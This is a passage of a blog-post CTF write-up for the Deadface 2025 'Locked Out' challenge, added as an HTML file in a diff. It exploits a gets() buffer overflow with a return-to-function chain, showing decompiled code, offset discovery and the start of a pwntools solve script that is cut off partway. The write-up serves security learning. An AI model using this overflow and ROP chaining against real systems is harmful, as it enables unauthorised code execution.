@@ -1,0 +1,210 @@
+<!DOCTYPE html><html lang="en" data-theme="dark" style="--brand-accent:#e11d2e;--brand-accent-text-dark:#ff6975;--brand-accent-text-light:#a7192a"> <head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><meta name="description" content="I will make a slight change on how the article will be. Instead of one CTF per article, I will make one challenge per article. This will ensure to ease my future writeup reference."><meta name="author" content="Syihab Dhiaulhaq"><link rel="canonical" href="https://syihabdhiaulhaq.my/2025/10/26/pwn1-deadface2025/"><meta property="og:type" content="article"><meta property="og:site_name" content="hikki の blog"><meta property="og:title" content="PWN - ROP (Deadface CTF 2025) · hikki の blog"><meta property="og:description" content="I will make a slight change on how the article will be. Instead of one CTF per article, I will make one challenge per article. This will ensure to ease my future writeup reference."><meta property="og:url" content="https://syihabdhiaulhaq.my/2025/10/26/pwn1-deadface2025/"><meta property="og:image" content="https://syihabdhiaulhaq.my/images/covers/deadface2025.png"><meta property="article:published_time" content="2025-10-26T07:46:40.000Z"><meta property="article:tag" content="CTF"><meta property="article:tag" content="ROP"><meta property="article:tag" content="Ret2Libc"><meta name="twitter:card" content="summary_large_image"><meta name="twitter:title" content="PWN - ROP (Deadface CTF 2025) · hikki の blog"><meta name="twitter:description" content="I will make a slight change on how the article will be. Instead of one CTF per article, I will make one challenge per article. This will ensure to ease my future writeup reference."><meta name="twitter:image" content="https://syihabdhiaulhaq.my/images/covers/deadface2025.png"><title>PWN - ROP (Deadface CTF 2025) · hikki の blog</title><script>
+      try {
+        const theme = localStorage.getItem("kyvrtseu-theme");
+        if (theme === "light" || theme === "dark")
+          document.documentElement.dataset.theme = theme;
+      } catch {}
+    </script><!-- Cloudflare Web Analytics --><script defer src="https://static.cloudflareinsights.com/beacon.min.js" data-cf-beacon="{&quot;token&quot;: &quot;04b77205afac403c9715d5351078d1d9&quot;}"></script><link rel="stylesheet" href="/_astro/_page_.CdYHZ0vZ.css">
+<link rel="stylesheet" href="/_astro/about.D4SoKciI.css">
+<link rel="stylesheet" href="/_astro/_slug_.BRn8IODJ.css">
+<link rel="stylesheet" href="/_astro/_slug_.BwMckpLq.css"><script type="module" src="/_astro/page.8D0meccd.js"></script></head> <body class="prototype-shell"> <a class="skip" href="#content">Skip to content</a> <header class="hub-navbar"> <div class="hub-navbar-inner"> <a class="hub-brand" href="/"> hikki の blog </a> <nav class="hub-desktop-nav" aria-label="Primary navigation"> <a href="/"> Home </a><a href="/study-notes/"> Study Notes </a><a href="/writing/" aria-current="page"> Writing </a><a href="/about/"> About </a> </nav> <div class="hub-nav-tools"> <details class="hub-mobile-nav"> <summary aria-label="Navigation menu"> <span>Menu</span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"> <path d="m6 9 6 6 6-6"></path> </svg> </summary> <nav aria-label="Primary navigation"> <a href="/"> Home </a><a href="/study-notes/"> Study Notes </a><a href="/writing/" aria-current="page"> Writing </a><a href="/about/"> About </a> </nav> </details> <button type="button" id="open-search" aria-label="Search site" title="Search site"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"> <path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle> </svg></button> <button type="button" id="theme" aria-label="Light mode" aria-pressed="false" title="Toggle light mode"><svg class="sun" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"> <circle cx="12" cy="12" r="4"></circle><path d="M12 2v2"></path><path d="M12 20v2"></path><path d="m4.93 4.93 1.41 1.41"></path><path d="m17.66 17.66 1.41 1.41"></path><path d="M2 12h2"></path><path d="M20 12h2"></path><path d="m6.34 17.66-1.41 1.41"></path><path d="m19.07 4.93-1.41 1.41"></path> </svg><svg class="moon" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"> <path d="M20.985 12.486a9 9 0 1 1-9.473-9.472c.405-.022.617.46.402.803a6 6 0 0 0 8.268 8.268c.344-.215.825-.004.803.401"></path> </svg></button> </div> </div> </header> <main id="content" class="wrap hub-full-width">  <div class="article-page"> <div class="article-topbar"> <a class="article-back" href="/writing/"> <span aria-hidden="true">←</span> Writing
+</a> </div> <header class="article-header"> <p class="eyebrow"> CTF writeup · Writeup </p> <h1>PWN - ROP (Deadface CTF 2025)</h1> <p class="article-deck">I will make a slight change on how the article will be. Instead of one CTF per article, I will make one challenge per article. This will ensure to ease my future writeup reference.</p> <div class="article-meta"> <time datetime="2025-10-26T07:46:40.000Z"> 26 October 2025 </time> <span>
+Updated  <time datetime="2025-10-26T07:57:01.620Z"> 26 October 2025 </time> </span> <span>3 min read</span> <span>610 words</span> <span>Syihab Dhiaulhaq</span> </div> <ul class="article-tags" aria-label="Tags"> <li>#CTF</li><li>#ROP</li><li>#Ret2Libc</li> </ul> </header> <figure class="article-cover"> <img src="/images/covers/deadface2025.png" alt="" loading="eager" decoding="async"> </figure> <div class="article-body-grid"> <div class="article-body-main"> <div class="article-toc-inline-slot"> <details class="article-toc article-toc-inline" open data-article-toc-panel><summary>On this page</summary><nav aria-label="On this page"><ul class="article-toc-list"><li><a href="#locked-out" data-article-toc-link="locked-out">Locked Out</a></li><li class="article-toc-subheading"><a href="#desc" data-article-toc-link="desc">Desc:</a></li><li class="article-toc-subheading"><a href="#solution" data-article-toc-link="solution">Solution</a></li></ul></nav></details> </div> <article class="article-prose" data-pagefind-body> <span hidden data-pagefind-meta="title">PWN - ROP (Deadface CTF 2025)</span>  <p>I will make a slight change on how the article will be. Instead of one CTF per article, I will make one challenge per article. This will ensure to ease my future writeup reference</p>
+<h2 id="locked-out"><a aria-hidden="true" tabindex="-1" href="#locked-out"><span class="icon icon-link"></span></a>Locked Out</h2>
+<p>Points: 100</p>
+<p>Created By: @SpiffyLich</p>
+<h3 id="desc"><a aria-hidden="true" tabindex="-1" href="#desc"><span class="icon icon-link"></span></a>Desc:</h3>
+<p>We found this program on one of the old drives DEADFACE threw out. We think they’re using it on a server somewhere as a way for members to ‘log in…’ and to keep other people out.</p>
+<p>No password seems to work. Looking it over, it seems vulnerable enough— but how on earth do you open a lock with no key?</p>
+<p>Submit the flag as deadface{flag text}.</p>
+<p><a href="https://tinyurl.com/j6ne2w5m">Download ZIP</a></p>
+<p>SHA1: 57c90bfab249ef976846cce8fc586860a2ec7447</p>
+<p>env01.deadface.io:9999</p>
+<h3 id="solution"><a aria-hidden="true" tabindex="-1" href="#solution"><span class="icon icon-link"></span></a>Solution</h3>
+<p>running the file normally:</p>
+<pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>syihab@uky0v1s$ ./lockpick</span></span>
+<span class="line"><span>PROGRAM SECURED...</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢀⣀⣤⣤⣤⣄⣀⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⠀⠀⢀⣴⣾⣿⣿⣿⣿⣿⣿⣿⣿⣷⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⠀⣰⣿⣿⣿⠟⠉⠀⠀⠀⠈⠙⠿⣿⣿⣷⡄⠀⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⢰⣿⣿⡿⠁⠀⠀⠀⠀⠀⠀⠀⠀⠙⣿⣿⣿⡀⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⣸⣿⣿⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢹⣿⣿⡇⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⣿⣿⣿⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢸⣿⣿⡇⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⢿⣿⣿⠇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠸⣿⣿⡇⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⢠⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⡀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⣿⣿⣿⣿⣿⣿⣿⣿⡿⠋⠉⠉⠛⣿⣿⣿⣿⣿⣿⣿⣿⣷⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⣿⣿⣿⣿⣿⣿⣿⣿⡇⠀⠀⠀⠀⣸⣿⣿⣿⣿⣿⣿⣿⣿⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⣿⣿⣿⣿⣿⣿⣿⣿⣿⡶⠀⠀⣾⣿⣿⣿⣿⣿⣿⣿⣿⣿⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⢻⣿⣿⣿⣿⣿⣿⣿⣿⠃⠀⠀⠸⣿⣿⣿⣿⣿⣿⣿⣿⠏⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠙⢿⣿⣿⣿⣿⣿⡏⠀⠀⠀⠀⢻⣿⣿⣿⣿⣿⡿⠃⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⠀⠈⠛⢿⣿⣿⣶⣶⣶⣶⣶⣾⣿⣿⠿⠛⠁⠀⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠉⠉⠙⠛⠛⠉⠉⠉⠀⠀</span></span>
+<span class="line"><span>How do you open a lock with no key?</span></span>
+<span class="line"><span>a</span></span>
+<span class="line"><span>Trying to unlock...</span></span>
+<span class="line"><span>darn, not the right order...</span></span></code></pre>
+<p>Testing buffer overflow by giving 100 bytes of input:</p>
+<pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>syihab@uky0v1s$ ./lockpick</span></span>
+<span class="line"><span>PROGRAM SECURED...</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢀⣀⣤⣤⣤⣄⣀⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⠀⠀⢀⣴⣾⣿⣿⣿⣿⣿⣿⣿⣿⣷⣄⠀⠀⠀⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⠀⣰⣿⣿⣿⠟⠉⠀⠀⠀⠈⠙⠿⣿⣿⣷⡄⠀⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⢰⣿⣿⡿⠁⠀⠀⠀⠀⠀⠀⠀⠀⠙⣿⣿⣿⡀⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⣸⣿⣿⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢹⣿⣿⡇⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⣿⣿⣿⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢸⣿⣿⡇⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⢿⣿⣿⠇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠸⣿⣿⡇⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⢠⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⣤⡀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⣿⣿⣿⣿⣿⣿⣿⣿⡿⠋⠉⠉⠛⣿⣿⣿⣿⣿⣿⣿⣿⣷⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⣿⣿⣿⣿⣿⣿⣿⣿⡇⠀⠀⠀⠀⣸⣿⣿⣿⣿⣿⣿⣿⣿⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⣿⣿⣿⣿⣿⣿⣿⣿⣿⡶⠀⠀⣾⣿⣿⣿⣿⣿⣿⣿⣿⣿⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⢻⣿⣿⣿⣿⣿⣿⣿⣿⠃⠀⠀⠸⣿⣿⣿⣿⣿⣿⣿⣿⠏⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠙⢿⣿⣿⣿⣿⣿⡏⠀⠀⠀⠀⢻⣿⣿⣿⣿⣿⡿⠃⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⠀⠈⠛⢿⣿⣿⣶⣶⣶⣶⣶⣾⣿⣿⠿⠛⠁⠀⠀⠀⠀⠀⠀⠀</span></span>
+<span class="line"><span>⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠉⠉⠙⠛⠛⠉⠉⠉⠀⠀</span></span>
+<span class="line"><span>How do you open a lock with no key?</span></span>
+<span class="line"><span>aaaaaaaabaaaaaaacaaaaaaadaaaaaaaeaaaaaaafaaaaaaagaaaaaaahaaaaaaaiaaaaaaajaaaaaaakaaaaaaalaaaaaaamaaa</span></span>
+<span class="line"><span>Segmentation fault (core dumped)</span></span></code></pre>
+<p>Decompiled Code:</p>
+<pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="c"><code><span class="line"><span style="color:#FF7B72">void</span><span style="color:#D2A8FF"> pick1</span><span style="color:#E6EDF3">(</span><span style="color:#FF7B72">void</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#E6EDF3">{</span></span>
+<span class="line"><span style="color:#FF7B72">  if</span><span style="color:#E6EDF3"> (pin4 </span><span style="color:#FF7B72">==</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">) {</span></span>
+<span class="line"><span style="color:#D2A8FF">    puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"Pin 1 clicked!"</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#E6EDF3">    pin1 </span><span style="color:#FF7B72">=</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#FF7B72">    return</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#E6EDF3">  }</span></span>
+<span class="line"><span style="color:#D2A8FF">  puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"The Lock resists... a pin was skipped!"</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#8B949E">                    // WARNING: Subroutine does not return</span></span>
+<span class="line"><span style="color:#D2A8FF">  exit</span><span style="color:#E6EDF3">(</span><span style="color:#79C0FF">0</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#E6EDF3">}</span></span></code></pre>
+<pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="c"><code><span class="line"><span style="color:#FF7B72">void</span><span style="color:#D2A8FF"> pick2</span><span style="color:#E6EDF3">(</span><span style="color:#FF7B72">void</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#E6EDF3">{</span></span>
+<span class="line"><span style="color:#FF7B72">  if</span><span style="color:#E6EDF3"> (pin1 </span><span style="color:#FF7B72">==</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">) {</span></span>
+<span class="line"><span style="color:#D2A8FF">    puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"Pin 2 clicked!"</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#E6EDF3">    pin2 </span><span style="color:#FF7B72">=</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#D2A8FF">    strcpy</span><span style="color:#E6EDF3">(shell,TrueShell);</span></span>
+<span class="line"><span style="color:#FF7B72">    return</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#E6EDF3">  }</span></span>
+<span class="line"><span style="color:#D2A8FF">  puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"The Lock resists... a pin was skipped!"</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#8B949E">                    // WARNING: Subroutine does not return</span></span>
+<span class="line"><span style="color:#D2A8FF">  exit</span><span style="color:#E6EDF3">(</span><span style="color:#79C0FF">0</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#E6EDF3">}</span></span></code></pre>
+<pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="c"><code><span class="line"><span style="color:#FF7B72">void</span><span style="color:#D2A8FF"> pick3</span><span style="color:#E6EDF3">(</span><span style="color:#FF7B72">void</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#E6EDF3">{</span></span>
+<span class="line"><span style="color:#D2A8FF">  puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"Pin 3 clicked!"</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#E6EDF3">  pin3 </span><span style="color:#FF7B72">=</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#FF7B72">  return</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#E6EDF3">}</span></span></code></pre>
+<pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="c"><code><span class="line"><span style="color:#FF7B72">void</span><span style="color:#D2A8FF"> pick4</span><span style="color:#E6EDF3">(</span><span style="color:#FF7B72">void</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#E6EDF3">{</span></span>
+<span class="line"><span style="color:#FF7B72">  if</span><span style="color:#E6EDF3"> (pin5 </span><span style="color:#FF7B72">==</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">) {</span></span>
+<span class="line"><span style="color:#D2A8FF">    puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"Pin 4 clicked!"</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#E6EDF3">    pin4 </span><span style="color:#FF7B72">=</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#FF7B72">    return</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#E6EDF3">  }</span></span>
+<span class="line"><span style="color:#D2A8FF">  puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"The Lock resists... a pin was skipped!"</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#8B949E">                    // WARNING: Subroutine does not return</span></span>
+<span class="line"><span style="color:#D2A8FF">  exit</span><span style="color:#E6EDF3">(</span><span style="color:#79C0FF">0</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#E6EDF3">}</span></span></code></pre>
+<pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="c"><code><span class="line"><span style="color:#FF7B72">void</span><span style="color:#D2A8FF"> pick5</span><span style="color:#E6EDF3">(</span><span style="color:#FF7B72">void</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#E6EDF3">{</span></span>
+<span class="line"><span style="color:#FF7B72">  if</span><span style="color:#E6EDF3"> (pin3 </span><span style="color:#FF7B72">==</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">) {</span></span>
+<span class="line"><span style="color:#D2A8FF">    puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"Pin 5 clicked!"</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#E6EDF3">    pin5 </span><span style="color:#FF7B72">=</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#FF7B72">    return</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#E6EDF3">  }</span></span>
+<span class="line"><span style="color:#D2A8FF">  puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"The Lock resists... a pin was skipped!"</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#8B949E">                    // WARNING: Subroutine does not return</span></span>
+<span class="line"><span style="color:#D2A8FF">  exit</span><span style="color:#E6EDF3">(</span><span style="color:#79C0FF">0</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#E6EDF3">}</span></span></code></pre>
+<pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="c"><code><span class="line"><span style="color:#FF7B72">void</span><span style="color:#D2A8FF"> vuln</span><span style="color:#E6EDF3">(</span><span style="color:#FF7B72">void</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#E6EDF3">{</span></span>
+<span class="line"><span style="color:#FF7B72">  char</span><span style="color:#E6EDF3"> local_48 [</span><span style="color:#79C0FF">64</span><span style="color:#E6EDF3">];</span></span>
+<span class="line"><span style="color:#E6EDF3">  </span></span>
+<span class="line"><span style="color:#D2A8FF">  puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"PROGRAM SECURED... "</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#D2A8FF">  print_lock</span><span style="color:#E6EDF3">();</span></span>
+<span class="line"><span style="color:#D2A8FF">  puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"How do you open a lock with no key?"</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#D2A8FF">  gets</span><span style="color:#E6EDF3">(local_48);</span></span>
+<span class="line"><span style="color:#FF7B72">  return</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#E6EDF3">}</span></span></code></pre>
+<pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="c"><code><span class="line"><span style="color:#E6EDF3">undefined8 </span><span style="color:#D2A8FF">main</span><span style="color:#E6EDF3">(</span><span style="color:#FF7B72">void</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#E6EDF3">{</span></span>
+<span class="line"><span style="color:#D2A8FF">  setbuf</span><span style="color:#E6EDF3">(stdout,(</span><span style="color:#FF7B72">char</span><span style="color:#FF7B72"> *</span><span style="color:#E6EDF3">)</span><span style="color:#FF7B72">0x</span><span style="color:#79C0FF">0</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#D2A8FF">  vuln</span><span style="color:#E6EDF3">();</span></span>
+<span class="line"><span style="color:#D2A8FF">  puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"Trying to unlock..."</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#FF7B72">  if</span><span style="color:#E6EDF3"> ((((pin1 </span><span style="color:#FF7B72">==</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">) </span><span style="color:#FF7B72">&#x26;&#x26;</span><span style="color:#E6EDF3"> (pin2 </span><span style="color:#FF7B72">==</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">)) </span><span style="color:#FF7B72">&#x26;&#x26;</span><span style="color:#E6EDF3"> (pin3 </span><span style="color:#FF7B72">==</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">)) </span><span style="color:#FF7B72">&#x26;&#x26;</span><span style="color:#E6EDF3"> ((pin4 </span><span style="color:#FF7B72">==</span><span style="color:#79C0FF"> 1</span><span style="color:#FF7B72"> &#x26;&#x26;</span><span style="color:#E6EDF3"> (pin5 </span><span style="color:#FF7B72">==</span><span style="color:#79C0FF"> 1</span><span style="color:#E6EDF3">)))) {</span></span>
+<span class="line"><span style="color:#D2A8FF">    system</span><span style="color:#E6EDF3">(shell);</span></span>
+<span class="line"><span style="color:#E6EDF3">  }</span></span>
+<span class="line"><span style="color:#FF7B72">  else</span><span style="color:#E6EDF3"> {</span></span>
+<span class="line"><span style="color:#D2A8FF">    puts</span><span style="color:#E6EDF3">(</span><span style="color:#A5D6FF">"darn, not the right order..."</span><span style="color:#E6EDF3">);</span></span>
+<span class="line"><span style="color:#E6EDF3">  }</span></span>
+<span class="line"><span style="color:#FF7B72">  return</span><span style="color:#79C0FF"> 0</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#E6EDF3">}</span></span></code></pre>
+<p>TLDR:<br>
+<code>gets()</code> in <code>vuln()</code> lets us overwrite RIP and call the “pin” functions in the only valid dependency order. That sets all globals and copies the real command into shell. We then return to main so the program rechecks the pins and runs system(shell).</p>
+<p>Pin setters (with deps):</p>
+<p><code>pick3()</code> → sets <code>pin3</code> (no precondition)</p>
+<p><code>pick5()</code> → requires <code>pin3==1</code></p>
+<p><code>pick4()</code> → requires <code>pin5==1</code></p>
+<p><code>pick1()</code> → requires <code>pin4==1</code></p>
+<p><code>pick2()</code> → requires <code>pin1==1</code>, and does strcpy(shell, TrueShell)</p>
+<p>If a precondition fails, the function calls exit(0).</p>
+<hr>
+<p><strong>Vulnerability</strong></p>
+<ul>
+<li>
+<p>Buffer overflow via <code>gets()</code> in <code>vuln()</code> (no bounds checking).</p>
+</li>
+<li>
+<p>Typical x64 overflow offset: <code>64 (buf) + 8 (saved RBP)</code> = 72 bytes.</p>
+</li>
+</ul>
+<p><img src="/images/writing/pwn1-deadface2025/image-01.png" alt="image"></p>
+<pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>pwndbg> cyclic -l jaaaaaaa</span></span>
+<span class="line"><span>Finding cyclic pattern of 8 bytes: b'jaaaaaaa' (hex: 0x6a61616161616161)</span></span>
+<span class="line"><span>Found at offset 72</span></span></code></pre>
+<hr>
+<p><strong>Exploit Idea</strong></p>
+<p>Use a <code>ret2func</code> chain to call pin setters in the only safe order that avoids exit(0):</p>
+<p>Order:<br>
+pick3 → pick5 → pick4 → pick1 → pick2 → main</p>
+<p>Solve Script</p>
+<pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="python"><code><span class="line"><span style="color:#FF7B72">from</span><span style="color:#E6EDF3"> pwn </span><span style="color:#FF7B72">import</span><span style="color:#FF7B72"> *</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#8B949E"># Start program</span></span>
+<span class="line"><span style="color:#E6EDF3">io </span><span style="color:#FF7B72">=</span><span style="color:#E6EDF3"> process(</span><span style="color:#A5D6FF">'./lockpick'</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"><span style="color:#8B949E"># io = remote('env01.deadface.io',9999)</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#E6EDF3">elf </span><span style="color:#FF7B72">=</span><span style="color:#E6EDF3"> ELF(</span><span style="color:#A5D6FF">"./lockpick"</span><span style="color:#E6EDF3">, </span><span style="color:#FFA657">checksec</span><span style="color:#FF7B72">=</span><span style="color:#79C0FF">False</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"><span style="color:#E6EDF3">pick3 </span><span style="color:#FF7B72">=</span><span style="color:#E6EDF3"> elf.symbols[</span><span style="color:#A5D6FF">'pick3'</span><span style="color:#E6EDF3">]</span></span>
+<span class="line"><span style="color:#E6EDF3">pick5 </span><span style="color:#FF7B72">=</span><span style="color:#E6EDF3"> elf.symbols[</span><span style="color:#A5D6FF">'pick5'</span><span style="color:#E6EDF3">]</span></span>
+<span class="line"><span style="color:#E6EDF3">pick4 </span><span style="color:#FF7B72">=</span><span style="color:#E6EDF3"> elf.symbols[</span><span style="color:#A5D6FF">'pick4'</span><span style="color:#E6EDF3">]</span></span>
+<span class="line"><span style="color:#E6EDF3">pick1 </span><span style="color:#FF7B72">=</span><span style="color:#E6EDF3"> elf.symbols[</span><span style="color:#A5D6FF">'pick1'</span><span style="color:#E6EDF3">]</span></span>
+<span class="line"><span style="color:#E6EDF3">pick2 </span><span style="color:#FF7B72">=</span><span style="color:#E6EDF3"> elf.symbols[</span><span style="color:#A5D6FF">'pick2'</span><span style="color:#E6EDF3">]</span></span>
+<span class="line"><span style="color:#E6EDF3">main  </span><span style="color:#FF7B72">=</span><span style="color:#E6EDF3"> elf.symbols[</span><span style="color:#A5D6FF">'main'</span><span style="color:#E6EDF3">]</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#E6EDF3">ret </span><span style="color:#FF7B72">=</span><span style="color:#E6EDF3"> p64(</span><span style="color:#FF7B72">0x</span><span style="color:#79C0FF">000000000040101a</span><span style="color:#E6EDF3">)</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#E6EDF3">offset </span><span style="color:#FF7B72">=</span><span style="color:#79C0FF"> 72</span></span>
